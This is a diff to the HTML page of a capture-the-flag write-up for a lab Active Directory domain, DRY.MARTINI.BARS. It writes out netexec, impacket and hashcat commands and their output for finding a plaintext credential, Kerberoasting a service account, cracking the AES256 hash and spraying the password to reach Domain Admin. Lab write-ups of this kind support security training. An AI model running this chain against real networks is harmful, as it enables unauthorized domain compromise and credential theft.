@@ -9,6 +9,13 @@
   <link rel="stylesheet" href="../assets/style.css">
 </head>
 <body>
+<header class="page-header">
+  <span class="ph-title">MartiniAD</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Active Directory</span>
+  </div>
+</header>
 <div class="page">
 
   <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
@@ -24,6 +31,42 @@
 
   <div class="brief">
     <p><strong>The setup:</strong> VPN access to an internal network for a corporate domain called <code>DRY.MARTINI.BARS</code>. No credentials provided. The only public entry point is a network with a single domain controller reachable on its standard ports.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">Anonymous SMB</div>
+        <div class="ac-sub">notes share</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Credential Find</div>
+        <div class="ac-sub">mprice:*martini*</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">Kerberoast</div>
+        <div class="ac-sub">ATHENA_SVC</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">ID Hash Type</div>
+        <div class="ac-sub">AES256 / 19700</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">Crack + Spray</div>
+        <div class="ac-sub">athena.t0 (DA)</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">NTDS Dump</div>
+        <div class="ac-sub">krbtgt hash</div>
+      </div>
+    </div>
   </div>
 
   <section>
@@ -88,8 +131,8 @@ smb: \> quit
 
 cat notes.txt</code></pre>
           <p>The file is a personal to-do list. The last two lines read:</p>
-          <pre><code>creds
-mprice:*martini*</code></pre>
+          <pre><code><span class="cm">creds</span>
+<span class="cs">mprice:*martini*</span></code></pre>
           <p>Validating that it works against the DC:</p>
           <pre><code>netexec smb 10.1.166.235 -u mprice -p '*martini*'</code></pre>
           <p>The credential authenticates. <code>mprice</code> is now a valid domain account.</p>
@@ -123,11 +166,12 @@ impacket-GetUserSPNs -k -no-pass DRY.MARTINI.BARS/mprice -dc-ip 10.1.166.235 -re
         <div class="step-body">
           <div class="step-title">Read the hash type before picking a tool</div>
           <p>The number after <code>$krb5tgs$</code> is the Kerberos encryption type. This one is <code>18</code>, which is AES256. That determines everything about how to crack it.</p>
-          <pre><code># etype 23  = RC4   -> john --format=krb5tgs   OR  hashcat -m 13100
-# etype 17  = AES128 ->                             hashcat -m 19600
-# etype 18  = AES256 ->                             hashcat -m 19700  (john cannot crack this)
-
-hashcat -m 19700 kerberoast.txt /usr/share/wordlists/rockyou.txt</code></pre>
+          <pre><code><span class="cm"># etype 23  = RC4    john --format=krb5tgs  /  hashcat -m 13100</span>
+<span class="cm"># etype 17  = AES128                            hashcat -m 19600</span>
+<span class="cm"># etype 18  = AES256                            hashcat -m 19700  (john cannot crack this)</span>
+<span class="ca">$</span> <span class="cb">hashcat</span> -m <span class="cs">19700</span> kerberoast.txt /usr/share/wordlists/rockyou.txt
+<span class="cs">$krb5tgs$18$ATHENA_SVC$DRY.MARTINI.BARS$...:1dirtymartini</span>
+<span class="cm">Status: Cracked  Speed: 6897 H/s</span></code></pre>
           <p>The hash cracks at around position 380,000 in rockyou. The plaintext password is recovered.</p>
           <div class="notebook">
             <span class="tag">Why this works</span>
@@ -141,10 +185,15 @@ hashcat -m 19700 kerberoast.txt /usr/share/wordlists/rockyou.txt</code></pre>
         <div class="step-body">
           <div class="step-title">Spray the cracked password across all domain accounts</div>
           <p>Every cracked password gets sprayed before moving on. First, enumerate all domain accounts:</p>
-          <pre><code>netexec smb 10.1.166.235 -u ATHENA_SVC -p '1dirtymartini' --users | awk '{print $5}' > users.txt</code></pre>
-          <p>Six accounts: Administrator, Guest, krbtgt, mprice, athena.t0, ATHENA_SVC. The domain password policy (readable from SYSVOL via SMB) has <code>LockoutBadCount = 0</code>, so spraying all of them carries no lockout risk.</p>
-          <pre><code>netexec smb 10.1.166.235 -u users.txt -p '1dirtymartini' --continue-on-success</code></pre>
-          <p><code>athena.t0</code> authenticates with the same password and comes back marked <strong>(Pwn3d!)</strong>, indicating local admin on the DC itself. <code>athena.t0</code> is a Domain Admin.</p>
+          <pre><code><span class="ca">$</span> <span class="cb">netexec smb</span> 10.1.166.235 -u ATHENA_SVC -p '1dirtymartini' --users | awk '{print $5}' > users.txt
+<span class="cm">Administrator Guest krbtgt mprice athena.t0 ATHENA_SVC</span>
+<span class="ca">$</span> <span class="cb">netexec smb</span> 10.1.166.235 -u users.txt -p '1dirtymartini' --continue-on-success
+<span class="cm">SMB   DC01   [-] DRY.MARTINI.BARS\Administrator:1dirtymartini</span>
+<span class="cm">SMB   DC01   [-] DRY.MARTINI.BARS\krbtgt:1dirtymartini</span>
+<span class="cm">SMB   DC01   [-] DRY.MARTINI.BARS\mprice:1dirtymartini</span>
+<span class="cs">SMB   DC01   [+] DRY.MARTINI.BARS\athena.t0:1dirtymartini (Pwn3d!)</span>
+<span class="cs">SMB   DC01   [+] DRY.MARTINI.BARS\ATHENA_SVC:1dirtymartini</span></code></pre>
+          <p>The domain password policy (readable from SYSVOL via SMB) has <code>LockoutBadCount = 0</code>, so spraying all accounts carries no lockout risk. <code>athena.t0</code> comes back <strong>(Pwn3d!)</strong>, indicating local admin on the DC — a Domain Admin account sharing the service account password.</p>
           <div class="notebook">
             <span class="tag">Why this works</span>
             <p>Service accounts and the administrators who manage them share the same password far more often than policy intends. A single Kerberoastable service account is therefore frequently a stepping stone to a privileged account that re-used its password. The spray is the cheapest step in the whole chain and the most likely to pay off immediately.</p>
